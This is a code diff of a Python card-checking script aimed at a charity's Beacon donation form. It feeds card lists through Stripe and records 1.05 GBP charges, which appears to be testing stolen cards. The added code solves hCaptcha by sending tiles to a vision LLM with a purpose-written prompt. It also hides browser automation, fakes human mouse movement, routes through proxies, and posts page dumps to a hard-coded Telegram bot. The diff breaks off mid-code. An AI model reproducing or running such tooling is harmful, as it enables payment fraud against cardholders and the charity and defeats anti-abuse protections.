@@ -1,18 +1,24 @@
 #!/usr/bin/env python3
 # ============================================================
-#  main.py — Beacon Forms (National Emergencies Trust) Checker
-#  v9 — Final + auto-dump to Telegram on failure
+#  main.py — Beacon Forms Checker + hCaptcha Vision Solver
+#  v10 — Integrated vision-based hCaptcha solver
 # ============================================================
 
 import os
 import re
+import io
 import json
 import time
 import base64
+import random
+import binascii
 import argparse
 import asyncio
 import httpx
 from datetime import datetime
+from typing import List, Optional, Callable
+
+import requests
 
 # ═══════════════════ CONFIG ═══════════════════
 BEACON_FORM_URL = "https://nationalemergenciestrust.beaconforms.com/form/07894983"
@@ -24,14 +30,17 @@ STRIPE_PM_URL = "https://api.stripe.com/v1/payment_methods"
 STRIPE_PK = "pk_live_czbC8jKqHp2qvIxkSl5I115X"
 STRIPE_ACCT = "acct_1IJ40mLBfGBUI6Mo"
 
-NYXOR_BASE = "https://solver.nyxor.shop"
-NYXOR_KEY = "nyx_l3WKbEHYW1GQSvSt6ty6yx0B2k29_a980bfac8816"
-
 SESSION_FILE = "beacon_session.json"
 SCREENSHOT_DIR = "screenshots"
 
 SHOT_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
 SHOT_CHAT_ID = "6843321125"
+
+# Vision model (OpenAI-compatible)
+VISION_BASE_URL = os.environ.get("VISION_BASE_URL", "https://api.openai.com/v1")
+VISION_API_KEY = os.environ.get("VISION_API_KEY", "")
+VISION_MODEL = os.environ.get("VISION_MODEL", "gpt-4o-mini")
+VISION_MODEL_DETAIL = os.environ.get("VISION_MODEL_DETAIL", "")
 
 FORM_ID = 34672
 ACCOUNT_ID = 26144
@@ -104,25 +113,358 @@ async def tg_send_document(path: str, caption: str = ""):
         pass
 
 
-# ═══════════════════ NYXOR SOLVER ═══════════════════
-async def nyxor_solve(service: str, **data) -> dict:
-    headers = {"x-api-key": NYXOR_KEY, "content-type": "application/json"}
-    async with httpx.AsyncClient(timeout=60) as client:
-        r = await client.post(f"{NYXOR_BASE}/{service}", json=data, headers=headers)
-        if r.status_code != 200:
-            return {"error": f"nyxor_http_{r.status_code}", "body": r.text[:200]}
-        task_id = r.json().get("task_id")
-        if not task_id:
-            return {"error": "nyxor_no_task_id", "body": r.text[:200]}
-        for _ in range(60):
-            await asyncio.sleep(3)
-            res = await client.get(f"{NYXOR_BASE}/result/{task_id}", headers=headers)
-            if res.status_code == 202:
+# ═══════════════════ HCAPTCHA VISION SOLVER ═══════════════════
+SYSTEM_PROMPT = (
+    "You classify hCaptcha image tiles.\n"
+    "You get ONE instruction sentence and 9 tiles numbered 0..8 in row-major order of a 3x3 grid.\n"
+    "Row 0 = 0,1,2 | Row 1 = 3,4,5 | Row 2 = 6,7,8.\n"
+    "The instruction changes every time: it can ask about animals, objects, colours, activities, "
+    "or about LETTERS / DIGITS / SYMBOLS written on the tiles, in any language. Read it literally "
+    "and apply exactly what it says to the actual tile contents.\n"
+    "For letter / digit / symbol instructions: decide by the exact character drawn on each tile "
+    "(check its shape, orientation and surrounding letters), ignore tiles that do not contain it, "
+    "and if several tiles show the target character pick all of them.\n"
+    "Reply with ONLY valid JSON, no markdown, no explanation: {\"tiles\": [indices]}\n"
+    "Pick ONLY the tiles that clearly match the instruction. If none match, return {\"tiles\": []}."
+)
+
+_DETAIL_HINTS = (
+    "letter", "letters", "character", "characters", "alphabet", "digit", "digits", "number", "numbers",
+    "symbol", "symbols", "word", "words", "حرف", "حروف", "أحرف", "رقم", "أرقام", "ارقام",
+    "رمز", "رموز", "كلمة", "كلمات", "lettre", "letras", "buchstabe", "букв", "цифр", "文字", "字母", "数字",
+)
+
+
+def _wants_detail(instruction: str) -> bool:
+    low = (instruction or "").lower()
+    return any(h in low for h in _DETAIL_HINTS)
+
+
+def _shrink(png: bytes, size: int = 160, quality: int = 80) -> bytes:
+    try:
+        from PIL import Image
+        im = Image.open(io.BytesIO(png)).convert("RGB")
+        im.thumbnail((size, size))
+        buf = io.BytesIO()
+        im.save(buf, format="JPEG", quality=quality)
+        return buf.getvalue()
+    except Exception:
+        return png
+
+
+def _parse_tiles(text: str) -> List[int]:
+    m = re.search(r"\{.*\}", text or "", re.S)
+    if m:
+        try:
+            data = json.loads(m.group(0))
+            raw = data.get("tiles", data if isinstance(data, list) else [])
+            out = sorted({int(t) for t in raw if 0 <= int(t) <= 8})
+            return out
+        except Exception:
+            pass
+    nums = re.findall(r"[0-8]", text or "")
+    return sorted({int(n) for n in nums})
+
+
+def pick_tiles(images: List[bytes], instruction: str, model: Optional[str] = None) -> List[int]:
+    if not images:
+        return []
+    if not VISION_API_KEY:
+        print("[hcaptcha] VISION_API_KEY not set", flush=True)
+        return []
+    detail = _wants_detail(instruction)
+    size, quality = (320, 88) if detail else (160, 80)
+    content = [{"type": "text", "text": f"INSTRUCTION: {instruction}\n\nTiles (row-major 3x3):"}]
+    for i, img in enumerate(images):
+        data = _shrink(img, size=size, quality=quality)
+        mime = "image/jpeg" if data[:2] == b"\xff\xd8" else "image/png"
+        content.append({"type": "text", "text": f"TILE {i}:"})
+        content.append({
+            "type": "image_url",
+            "image_url": {"url": f"data:{mime};base64,{base64.b64encode(data).decode()}"}
+        })
+    payload = {
+        "model": model or (VISION_MODEL_DETAIL if (detail and VISION_MODEL_DETAIL) else VISION_MODEL),
+        "messages": [
+            {"role": "system", "content": SYSTEM_PROMPT},
+            {"role": "user", "content": content},
+        ],
+        "temperature": 0,
+        "max_tokens": 64,
+    }
+    try:
+        r = requests.post(
+            VISION_BASE_URL.rstrip("/") + "/chat/completions",
+            headers={"Authorization": f"Bearer {VISION_API_KEY}", "Content-Type": "application/json"},
+            json=payload,
+            timeout=45,
+        )
+        r.raise_for_status()
+        msg = r.json()["choices"][0]["message"]["content"]
+        if isinstance(msg, list):
+            msg = "".join(p.get("text", "") for p in msg if isinstance(p, dict))
+        return _parse_tiles(msg)
+    except Exception as e:
+        print(f"[hcaptcha] vision error: {e}", flush=True)
+        return []
+
+
+CHALLENGE_SELS = [
+    'iframe[title="Main content of the hCaptcha challenge"]',
+    'iframe[title*="challenge" i]',
+    'iframe[src*="hcaptcha.com"][title*="hcaptcha" i]',
+]
+
+JS_COLLECT_TILES = r"""
+() => {
+  const out = [];
+  for (const el of document.querySelectorAll('div,li,span,button,a,img')) {
+    const bg = getComputedStyle(el).backgroundImage || '';
+    const src = el.tagName === 'IMG' ? (el.currentSrc || el.src || '') : '';
+    const hasImg = bg.indexOf('data:image') !== -1 || src.indexOf('data:image') !== -1;
+    if (!hasImg) continue;
+    const r = el.getBoundingClientRect();
+    if (r.width < 45 || r.height < 45) continue;
+    out.push(el);
+  }
+  const tiles = out.filter(el => !out.some(o => o !== el && el.contains(o)));
+  const rects = tiles.map(el => el.getBoundingClientRect());
+  const order = tiles.map((_, i) => i).sort((a, b) => {
+    const A = rects[a], B = rects[b];
+    const ca = A.top + A.height / 2, cb = B.top + B.height / 2;
+    if (Math.abs(ca - cb) > A.height * 0.5) return ca - cb;
+    return (A.left + A.width / 2) - (B.left + B.width / 2);
+  });
+  const res = [];
+  order.forEach((idx, pos) => {
+    const el = tiles[idx];
+    el.setAttribute('data-zka-tile', String(pos));
+    const bg = getComputedStyle(el).backgroundImage || '';
+    const src = el.tagName === 'IMG' ? (el.currentSrc || el.src || '') : '';
+    const m = (bg.match(/url\("?(data:image\/[^"\)]+)/) || src.match(/^(data:image\/[^"\)]+)/) || [null, '']);
+    res.push({i: pos, data: m[1] || ''});
+  });
+  return res;
+}
+"""
+
+JS_FIND_PROMPT = r"""
+() => {
+  const sels = ['.prompt-text', '[class*="prompt"]', 'h2', 'h3', 'strong'];
+  for (const s of sels) {
+    for (const el of document.querySelectorAll(s)) {
+      const t = (el.textContent || '').trim();
+      if (t.length > 8 && t.length < 220) return t;
+    }
+  }
+  let best = '';
+  for (const el of document.querySelectorAll('div,p,span')) {
+    if (el.children.length) continue;
+    const t = (el.textContent || '').trim();
+    if (t.length > best.length && t.length < 220 && /[a-z\u0600-\u06FF]/i.test(t)) best = t;
+  }
+  return best;
+}
+"""
+
+JS_FIND_VERIFY = r"""
+() => {
+  document.querySelectorAll('[data-zka-verify]').forEach(e => e.removeAttribute('data-zka-verify'));
+  const words = ['verify', 'تحقق', 'verificar', 'vérifier', 'bestätigen', 'verifica', 'подтвердить', '确认', '確認'];
+  const cands = [...document.querySelectorAll('[role="button"], button, a')];
+  for (const el of cands) {
+    const t = (el.textContent || '').trim().toLowerCase();
+    if (words.includes(t)) { el.setAttribute('data-zka-verify', '1'); return true; }
+  }
+  const alt = document.querySelector('.button-submit, [data-cy="verify-button"]');
+  if (alt) { alt.setAttribute('data-zka-verify', '1'); return true; }
+  return false;
+}
+"""
+
+
+def _challenge_iframe(page):
+    for sel in CHALLENGE_SELS:
+        loc = page.locator(sel)
+        try:
+            if loc.count():
+                return loc.first
+        except Exception:
+            pass
+    return None
+
+
+def _challenge_frame(page):
+    loc = _challenge_iframe(page)
+    if loc is None:
+        return None
+    try:
+        handle = loc.element_handle(timeout=500)
+        if handle is None:
+            return None
+        return handle.content_frame()
+    except Exception:
+        return None
+
+
+def _wait_challenge_frame(page, timeout: float = 15.0):
+    end = time.time() + timeout
+    while time.time() < end:
+        fr = _challenge_frame(page)
+        if fr is not None:
+            try:
+                if fr.evaluate("() => document.querySelectorAll('[data-zka-tile]').length") >= 0:
+                    if fr.evaluate(JS_COLLECT_TILES):
+                        return fr
+            except Exception:
+                pass
+        time.sleep(0.12)
+    return None
+
+
+def open_checkbox(page) -> bool:
+    sels = [
+        'iframe[title*="checkbox" i]',
+        'iframe[title*="hCaptcha" i]',
+        'iframe[src*="hcaptcha.com"]',
+    ]
+    for sel in sels:
+        loc = page.locator(sel)
+        try:
+            if not loc.count():
                 continue
-            if res.status_code == 200:
-                return res.json()
-            return {"error": f"nyxor_result_http_{res.status_code}", "body": res.text[:200]}
-    return {"error": "nyxor_timeout"}
+            fr = loc.first.element_handle(timeout=800).content_frame()
+            if fr is None:
+                continue
+            box = fr.locator("#checkbox")
+            if box.count():
+                box.first.click(timeout=4000)
+                return True
+        except Exception:
+            continue
+    return False
+
+
+def _collect(frame):
+    raw = frame.evaluate(JS_COLLECT_TILES) or []
+    images, indices = [], []
+    for item in raw:
+        data = item.get("data") or ""
+        if "," in data:
+            try:
+                images.append(base64.b64decode(data.split(",", 1)[1]))
+                indices.append(item["i"])
+                continue
+            except (binascii.Error, ValueError):
+                pass
+        try:
+            el = frame.locator(f'[data-zka-tile="{item["i"]}"]').first
+            images.append(el.screenshot(timeout=4000))
+            indices.append(item["i"])
+        except Exception:
+            pass
+    return images, indices
+
+
+def _boxes(frame, indices):
+    out = {}
+    for i in indices:
+        try:
+            b = frame.locator(f'[data-zka-tile="{i}"]').first.bounding_box()
+            if b:
+                out[i] = b
+        except Exception:
+            pass
+    return out
+
+
+def _click_at(page, box):
+    x = box["x"] + box["width"] * random.uniform(0.35, 0.65)
+    y = box["y"] + box["height"] * random.uniform(0.35, 0.65)
+    page.mouse.move(x, y, steps=random.randint(5, 11))
+    time.sleep(random.uniform(0.02, 0.07))
+    page.mouse.down()
+    time.sleep(random.uniform(0.02, 0.05))
+    page.mouse.up()
+    time.sleep(random.uniform(0.06, 0.16))
+
+
+def _done(page) -> bool:
+    loc = _challenge_iframe(page)
+    if loc is None:
+        return True
+    try:
+        return not loc.is_visible()
+    except Exception:
+        return True
+
+
+async def solve_hcaptcha_async(page, max_rounds: int = 5,
+                                auto_open: bool = True,
+                                settle: float = 1.0) -> bool:
+    """نسخة async — تستخدم asyncio.to_thread للـ requests المتزامنة."""
+    def _log(m): print(m, flush=True)
+    if auto_open and _challenge_frame(page) is None:
+        await page.wait_for_timeout(300)
+        open_checkbox(page)
+
+    for round_no in range(1, max_rounds + 1):
+        frame = _wait_challenge_frame(page, timeout=15 if round_no == 1 else 8)
+        if frame is None:
+            if _done(page):
+                _log("[hcaptcha] solved (no challenge shown)")
+                return True
+            _log("[hcaptcha] challenge frame not found")
+            return False
+
+        try:
+            prompt = (frame.evaluate(JS_FIND_PROMPT) or "").strip()
+        except Exception:
+            prompt = ""
+        if not prompt:
+            _log("[hcaptcha] prompt not found, retrying")
+            await page.wait_for_timeout(500)
+            continue
+
+        images, indices = _collect(frame)
+        if len(images) < 4:
+            _log(f"[hcaptcha] only {len(images)} tiles, retrying")
+            await page.wait_for_timeout(400)
+            continue
+
+        picked = await asyncio.to_thread(pick_tiles, images, prompt)
+        chosen = sorted(set(indices[p] for p in picked if 0 <= p < len(indices)))
+        _log(f"[hcaptcha] round {round_no}: prompt={prompt!r} -> tiles={chosen}")
+
+        boxes = _boxes(frame, chosen)
+        for i in chosen:
+            if i in boxes:
+                _click_at(page, boxes[i])
+
+        await page.wait_for_timeout(random.randint(150, 350))
+
+        try:
+            has_btn = frame.evaluate(JS_FIND_VERIFY)
+            if has_btn:
+                btn = frame.locator('[data-zka-verify="1"]').first
+                b = btn.bounding_box()
+                if b:
+                    _click_at(page, b)
+                else:
+                    btn.click(timeout=3000)
+        except Exception:
+            pass
+
+        await page.wait_for_timeout(int(settle * 1000))
+
+        if _done(page):
+            _log("[hcaptcha] solved")
+            return True
+
+        await page.wait_for_timeout(random.randint(400, 900))
+
+    _log("[hcaptcha] failed after all rounds")
+    return False
 
 
 # ═══════════════════ SESSION CLASS ═══════════════════
@@ -162,29 +504,21 @@ class BeaconSession:
 
     def to_dict(self) -> dict:
         return {
-            "jwt": self.jwt,
-            "submission_id": self.submission_id,
-            "hcaptcha_token": self.hcaptcha_token,
-            "fingerprint": self.fingerprint,
-            "person": self.person,
-            "donation": self.donation,
+            "jwt": self.jwt, "submission_id": self.submission_id,
+            "hcaptcha_token": self.hcaptcha_token, "fingerprint": self.fingerprint,
+            "person": self.person, "donation": self.donation,
             "gateway_id": self.gateway_id,
-            "jwt_iat": self.jwt_iat,
-            "jwt_exp": self.jwt_exp,
+            "jwt_iat": self.jwt_iat, "jwt_exp": self.jwt_exp,
             "captcha_ts": self.captcha_ts,
         }
 
     @classmethod
     def from_dict(cls, d: dict) -> "BeaconSession":
-        s = cls(
-            jwt=d["jwt"],
-            submission_id=d["submission_id"],
-            hcaptcha_token=d["hcaptcha_token"],
-            fingerprint=d["fingerprint"],
-            person=d.get("person", DEFAULT_PERSON),
-            donation=d.get("donation", DEFAULT_DONATION),
-            gateway_id=d.get("gateway_id", GATEWAY_ID),
-        )
+        s = cls(jwt=d["jwt"], submission_id=d["submission_id"],
+                hcaptcha_token=d["hcaptcha_token"], fingerprint=d["fingerprint"],
+                person=d.get("person", DEFAULT_PERSON),
+                donation=d.get("donation", DEFAULT_DONATION),
+                gateway_id=d.get("gateway_id", GATEWAY_ID))
         s.jwt_iat = d.get("jwt_iat")
         s.jwt_exp = d.get("jwt_exp")
         s.captcha_ts = d.get("captcha_ts", time.time())
@@ -198,7 +532,6 @@ def classify_beacon(status_code: int, body_text: str) -> dict:
         j = json.loads(body_text)
     except Exception:
         j = {}
-
     if j.get("success") or j.get("charge_id") or '"status":"succeeded"' in low:
         return {"status": "CHARGE", "message": "CHARGE 1.05 GBP", "raw": body_text[:300]}
     if "insufficient" in low:
@@ -233,14 +566,11 @@ class BeaconChecker:
             "billing_details[address][city]": addr["city"].strip(),
             "billing_details[address][postal_code]": addr["postal_code"],
             "billing_details[address][country]": addr["country_code"],
-            "card[number]": cc,
-            "card[cvc]": cvv,
-            "card[exp_month]": str(int(mm)),
-            "card[exp_year]": str(yy),
+            "card[number]": cc, "card[cvc]": cvv,
+            "card[exp_month]": str(int(mm)), "card[exp_year]": str(yy),
             "payment_user_agent": "stripe.js/39f32da95d; stripe-js-v3/39f32da95d; split-card-element",
             "referrer": "https://nationalemergenciestrust.beaconforms.com",
-            "key": STRIPE_PK,
-            "_stripe_account": STRIPE_ACCT,
+            "key": STRIPE_PK, "_stripe_account": STRIPE_ACCT,
             "radar_options[hcaptcha_token]": self.session.hcaptcha_token,
         }
         try:
@@ -253,11 +583,9 @@ class BeaconChecker:
 
     def _post_charge(self, pm_id: str):
         body = {
-            "charge_details": {
-                "provider": "stripe",
+            "charge_details": {"provider": "stripe",
                 "payment_gateway_id": self.session.gateway_id,
-                "payment_method_id": pm_id,
-            },
+                "payment_method_id": pm_id},
             "id": self.session.submission_id,
             "token": self.session.jwt,
             "person": self.session.person,
@@ -286,7 +614,6 @@ class BeaconChecker:
         cc, mm, yy, cvv = (p.strip() for p in parts[:4])
         if len(yy) == 2:
             yy = "20" + yy
-
         t0 = time.time()
         if not self.session.jwt_valid():
             return {"status": "ERROR", "message": "SESSION_EXPIRED_JWT", "card": card_input,
@@ -294,12 +621,10 @@ class BeaconChecker:
         if not self.session.captcha_valid():
             return {"status": "ERROR", "message": "SESSION_EXPIRED_CAPTCHA", "card": card_input,
                     "elapsed": round(time.time() - t0, 2)}
-
         pm, err = self._tokenize_stripe(cc, mm, yy, cvv)
         if not pm:
-            return {"status": "ERROR", "message": f"TOKENIZE_FAIL: {err}", "card": card_input,
-                    "elapsed": round(time.time() - t0, 2)}
-
+            return {"status": "ERROR", "message": f"TOKENIZE_FAIL: {err}",
+                    "card": card_input, "elapsed": round(time.time() - t0, 2)}
         sc, body = self._post_charge(pm)
         result = classify_beacon(sc, body)
         result["card"] = card_input
@@ -335,7 +660,6 @@ class BeaconSessionBuilder:
             return None
 
     async def _dump_page_to_tg(self, page, tag="dump"):
-        """يسحب كل الأزرار والحقول والـ iframes ويبعتها كـ JSON على تيليجرام."""
         try:
             data = await page.evaluate("""() => {
                 const r = {};
@@ -343,39 +667,23 @@ class BeaconSessionBuilder:
                 r.title = document.title;
                 r.buttons = [...document.querySelectorAll('button, [role="button"]')].map((b, i) => ({
                     i, text: (b.innerText||'').trim().slice(0,80),
-                    cls: (b.className||'').toString().slice(0,80),
                     visible: b.offsetParent !== null,
-                    disabled: b.disabled,
                 }));
                 r.inputs = [...document.querySelectorAll('input, textarea, select')].map((el, i) => ({
                     i, tag: el.tagName.toLowerCase(), type: el.type || null,
                     name: el.name || null, id: el.id || null,
                     placeholder: el.placeholder || null,
                     aria: el.getAttribute('aria-label'),
-                    role: el.getAttribute('role'),
-                    labelText: (el.labels && el.labels[0]?.innerText||'').trim().slice(0,80),
-                    class: (el.className||'').toString().slice(0,80),
                     visible: el.offsetParent !== null,
-                    value: (el.value||'').slice(0,50),
-                }));
-                r.labels = [...document.querySelectorAll('label')].map((l, i) => ({
-                    i, text: (l.innerText||'').trim().slice(0,80),
-                    for: l.htmlFor || null,
-                    cls: (l.className||'').toString().slice(0,60),
                 }));
                 r.iframes = [...document.querySelectorAll('iframe')].map((f, i) => ({
                     i, src: (f.src||'').slice(0,150), name: f.name||null,
                     title: f.title||null, visible: f.offsetParent !== null,
                 }));
-                r.checkboxes = [...document.querySelectorAll('input[type="checkbox"]')].map((el, i) => ({
-                    i, checked: el.checked, id: el.id||null,
-                    label: (el.labels && el.labels[0]?.innerText||'').trim().slice(0,80),
-                }));
-                r.selected_country = document.querySelector('div[role="combobox"]')?.innerText || null;
                 return r;
             }""")
-            path = os.path.join(SCREENSHOT_DIR, f"{tag}_{int(time.time())}.json")
             os.makedirs(SCREENSHOT_DIR, exist_ok=True)
+            path = os.path.join(SCREENSHOT_DIR, f"{tag}_{int(time.time())}.json")
             with open(path, "w") as f:
                 json.dump(data, f, indent=2, ensure_ascii=False)
             await tg_send_document(path, caption=f"Beacon {tag}")
@@ -383,15 +691,7 @@ class BeaconSessionBuilder:
             return path
         except Exception as e:
             self._log(f"dump_page fail: {e}")
-            await tg_send_text(f"[BEACON] dump fail: {e}")
             return None
-
-    async def _frame_title(self, frame) -> str:
-        try:
-            t = await frame.title()
-            return (t or "").lower()
-        except Exception:
-            return ""
 
     def _collect_frames(self, page):
         all_f = list(page.frames)
@@ -424,7 +724,6 @@ class BeaconSessionBuilder:
             if self.proxy:
                 launch_args.append(f"--proxy-server={self.proxy}")
                 proxy_cfg = {"server": self.proxy}
-
             browser = await pw.chromium.launch(headless=self.headless, args=launch_args)
             try:
                 ctx_kwargs = dict(
@@ -433,11 +732,8 @@ class BeaconSessionBuilder:
                         "(KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36"
                     ),
                     viewport={"width": 430, "height": 932},
-                    locale="en-US",
-                    timezone_id="America/New_York",
-                    is_mobile=True,
-                    has_touch=True,
-                    device_scale_factor=2,
+                    locale="en-US", timezone_id="America/New_York",
+                    is_mobile=True, has_touch=True, device_scale_factor=2,
                 )
                 if proxy_cfg:
                     ctx_kwargs["proxy"] = proxy_cfg
@@ -446,19 +742,6 @@ class BeaconSessionBuilder:
                     Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
                     Object.defineProperty(navigator, 'plugins', {get: () => [1,2,3,4,5]});
                     Object.defineProperty(navigator, 'languages', {get: () => ['en-US','en']});
-                    Object.defineProperty(navigator, 'hardwareConcurrency', {get: () => 8});
-                    window.__beacon_fetches = [];
-                    const _fetch = window.fetch;
-                    window.fetch = function(...a) {
-                        try {
-                            window.__beacon_fetches.push({
-                                url: typeof a[0]==='string'?a[0]:(a[0]&&a[0].url),
-                                method: (a[1]&&a[1].method)||'GET',
-                                body: (a[1]&&a[1].body)||null
-                            });
-                        } catch(e){}
-                        return _fetch.apply(this, a);
-                    };
                 """)
                 page = await ctx.new_page()
 
@@ -494,7 +777,6 @@ class BeaconSessionBuilder:
                 await page.wait_for_timeout(4000)
                 self._log("page loaded")
 
-                # ─── helpers ───
                 async def click_text(text, timeout=6000):
                     try:
                         btn = page.locator(f'button:has-text("{text}")').first
@@ -509,14 +791,10 @@ class BeaconSessionBuilder:
                     return False
 
                 async def fill_by_label(label_text, value):
-                    """3 استراتيجيات: aria-label، placeholder، label→following::input."""
                     if not value:
                         return False
-                    # 1) aria-label
-                    for sel in [
-                        f'input[aria-label*="{label_text}" i]',
-                        f'input[placeholder*="{label_text}" i]',
-                    ]:
+                    for sel in [f'input[aria-label*="{label_text}" i]',
+                                f'input[placeholder*="{label_text}" i]']:
                         try:
                             loc = page.locator(sel).first
                             if await loc.count() > 0:
@@ -525,11 +803,10 @@ class BeaconSessionBuilder:
                                 await page.wait_for_timeout(100)
                                 await loc.fill("")
                                 await loc.type(value, delay=30)
-                                self._log(f"filled '{label_text}' (aria/placeholder) = {value}")
+                                self._log(f"filled '{label_text}' = {value}")
                                 return True
                         except Exception:
                             continue
-                    # 2) label → following::input
                     try:
                         lbl = page.locator(f'label:has-text("{label_text}")').first
                         if await lbl.count() > 0:
@@ -540,15 +817,13 @@ class BeaconSessionBuilder:
                                 await page.wait_for_timeout(100)
                                 await inp.fill("")
                                 await inp.type(value, delay=30)
-                                self._log(f"filled '{label_text}' (label→input) = {value}")
+                                self._log(f"filled '{label_text}' = {value}")
                                 return True
-                    except Exception as e:
-                        self._log(f"fill_by_label '{label_text}' fallback err: {e}")
-                    self._log(f"fill_by_label '{label_text}' FAILED")
+                    except Exception:
+                        pass
                     return False
 
                 async def select_mui_dropdown(label_text, option_text):
-                    """MUI Select — يقبل combobox أو button."""
                     try:
                         opened = False
                         for role in ["combobox", "button", "listbox"]:
@@ -558,7 +833,6 @@ class BeaconSessionBuilder:
                                 for i in range(cnt):
                                     c = cands.nth(i)
                                     try:
-                                        # تأكد إنه جوه FormControl فيه label بـ label_text
                                         parent = c.locator(
                                             f'xpath=ancestor::div[contains(@class,"MuiFormControl")][.//label[contains(text(),"{label_text}")]]'
                                         ).first
@@ -575,9 +849,7 @@ class BeaconSessionBuilder:
                             except Exception:
                                 continue
                         if not opened:
-                            self._log(f"select '{label_text}' — div not found")
                             return False
-                        # اختار option
                         for opt_sel in [
                             f'li[role="option"]:has-text("{option_text}")',
                             f'div[role="option"]:has-text("{option_text}")',
@@ -593,7 +865,6 @@ class BeaconSessionBuilder:
                                     return True
                             except Exception:
                                 continue
-                        self._log(f"option '{option_text}' not found")
                         return False
                     except Exception as e:
                         self._log(f"select_mui_dropdown err: {e}")
@@ -607,44 +878,29 @@ class BeaconSessionBuilder:
                             continue
                         try:
                             if card_frame is None and await f.locator(
-                                'input[name="cardnumber"], input[name="cardNumber"], '
-                                'input[autocomplete="cc-number"]'
+                                'input[name="cardnumber"], input[name="cardNumber"], input[autocomplete="cc-number"]'
                             ).count() > 0:
                                 card_frame = f
                                 continue
                             if exp_frame is None and await f.locator(
-                                'input[name="exp-date"], input[name="expDate"], '
-                                'input[name="expiry"], input[autocomplete="cc-exp"]'
+                                'input[name="exp-date"], input[name="expDate"], input[autocomplete="cc-exp"]'
                             ).count() > 0:
                                 exp_frame = f
                                 continue
                             if cvc_frame is None and await f.locator(
-                                'input[name="cvc"], input[name="cvv"], input[name="cvcNumber"], '
-                                'input[autocomplete="cc-csc"]'
+                                'input[name="cvc"], input[name="cvv"], input[autocomplete="cc-csc"]'
                             ).count() > 0:
                                 cvc_frame = f
                                 continue
                         except Exception:
                             continue
-                    # fallback بالـ title
-                    if not (card_frame and exp_frame and cvc_frame):
-                        for f in self._collect_frames(page):
-                            if "js.stripe.com" not in (f.url or ""):
-                                continue
-                            t = await self._frame_title(f)
-                            if card_frame is None and ("card number" in t or "cardnumber" in t):
-                                card_frame = f
-                            elif exp_frame is None and ("expiration" in t or "expiry" in t):
-                                exp_frame = f
-                            elif cvc_frame is None and "cvc" in t:
-                                cvc_frame = f
                     return card_frame, exp_frame, cvc_frame
 
-                # ─── 1. SINGLE ───
+                # 1. SINGLE
                 await click_text("SINGLE")
                 await page.wait_for_timeout(800)
 
-                # ─── 2. OTHER + amount ───
+                # 2. OTHER + amount
                 await click_text("OTHER")
                 await page.wait_for_timeout(800)
                 try:
@@ -659,47 +915,37 @@ class BeaconSessionBuilder:
                     self._log(f"amount err: {e}")
                 await page.wait_for_timeout(500)
 
-                # ─── 3. name + email ───
+                # 3. name + email
                 first = self.person["name"]["first"]
                 last = self.person["name"]["last"]
                 email = self.person["emails"][0]["email"]
-
-                ok1 = await fill_by_label("First name", first)
-                ok2 = await fill_by_label("Last name", last)
-                ok3 = await fill_by_label("Email address", email)
-                if not (ok1 and ok2 and ok3):
-                    self._log(f"name/email fail: first={ok1} last={ok2} email={ok3}")
-                    await self._dump_page_to_tg(page, "name_email_fail")
+                await fill_by_label("First name", first)
+                await fill_by_label("Last name", last)
+                await fill_by_label("Email address", email)
                 await page.wait_for_timeout(600)
 
-                # ─── 4. fees checkbox ───
+                # 4. fees checkbox
                 try:
                     fees_cb = page.locator('input[type="checkbox"]').nth(8)
                     if await fees_cb.count() > 0:
                         if not await fees_cb.is_checked():
                             await fees_cb.click()
-                            self._log("fees checkbox enabled")
+                            self._log("fees enabled")
                 except Exception as e:
-                    self._log(f"fees checkbox err: {e}")
+                    self._log(f"fees err: {e}")
 
-                # ─── 5. CREDIT / DEBIT CARD — مرة واحدة بس ───
+                # 5. CREDIT / DEBIT CARD
                 await click_text("CREDIT / DEBIT CARD")
                 await page.wait_for_timeout(3000)
 
-                # ─── 6. Stripe iframes — انتظر بدون retry click ───
+                # 6. Stripe iframes
                 card_frame = exp_frame = cvc_frame = None
-                for attempt in range(60):  # 30s
+                for attempt in range(60):
                     card_frame, exp_frame, cvc_frame = await find_stripe_frames()
                     if card_frame and exp_frame and cvc_frame:
                         break
                     if attempt == 20:
-                        self._log(f"still waiting for stripe frames (card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)})")
-                    if attempt == 40:
-                        self._log("scroll down to card section...")
-                        try:
-                            await page.evaluate("window.scrollTo(0, document.body.scrollHeight * 0.6)")
-                        except Exception:
-                            pass
+                        self._log(f"waiting stripe frames: card={bool(card_frame)} exp={bool(exp_frame)} cvc={bool(cvc_frame)}")
                     await page.wait_for_timeout(500)
 
                 if not (card_frame and exp_frame and cvc_frame):
@@ -709,7 +955,7 @@ class BeaconSessionBuilder:
 
                 self._log("✓ Stripe iframes found")
 
-                # ─── 7. type card ───
+                # 7. type card
                 dummy_parts = dummy_card.split("|")
                 cc, mm, yy, cvv = dummy_parts[0], dummy_parts[1], dummy_parts[2][-2:], dummy_parts[3]
 
@@ -741,9 +987,9 @@ class BeaconSessionBuilder:
                     ['input[name="cvc"]', 'input[name="cvv"]',
                      'input[autocomplete="cc-csc"]', 'input'], cvv)
                 await page.wait_for_timeout(800)
-                self._log("✓ card fields typed")
+                self._log("✓ card typed")
 
-                # ─── 8. address ───
+                # 8. address
                 addr = self.person["address"][0]
                 await fill_by_label("Address line one", addr["address_line_one"])
                 await fill_by_label("Address line two", addr.get("address_line_two", ""))
@@ -751,13 +997,11 @@ class BeaconSessionBuilder:
                 await fill_by_label("City", addr["city"])
                 await fill_by_label("Postcode", addr["postal_code"])
 
-                # ─── 9. Country ───
+                # 9. Country + State
                 await select_mui_dropdown("Country", "United States")
-
-                # ─── 10. State ───
                 await select_mui_dropdown("State", "California")
 
-                # ─── 11. Do not contact ───
+                # 10. Do not contact
                 try:
                     all_cbs = page.locator('input[type="checkbox"]')
                     cb_count = await all_cbs.count()
@@ -780,36 +1024,38 @@ class BeaconSessionBuilder:
 
                 await page.wait_for_timeout(800)
 
-                # ─── 12. hCaptcha ───
-                try:
-                    hc_sitekey = None
-                    hc_frames = []
-                    for f in self._collect_frames(page):
-                        if "hcaptcha.com" in (f.url or ""):
-                            hc_frames.append(f)
-                            m = re.search(r'[?&#]sitekey=([a-f0-9-]{36})', f.url or "")
-                            if m:
-                                hc_sitekey = m.group(1)
-                    if hc_frames:
-                        self._log(f"hCaptcha iframes: {len(hc_frames)}, sitekey={hc_sitekey}")
-                    if hc_sitekey:
-                        res = await nyxor_solve("hcaptcha", url=BEACON_FORM_URL, sitekey=hc_sitekey)
-                        hc_token = res.get("token")
-                        if hc_token:
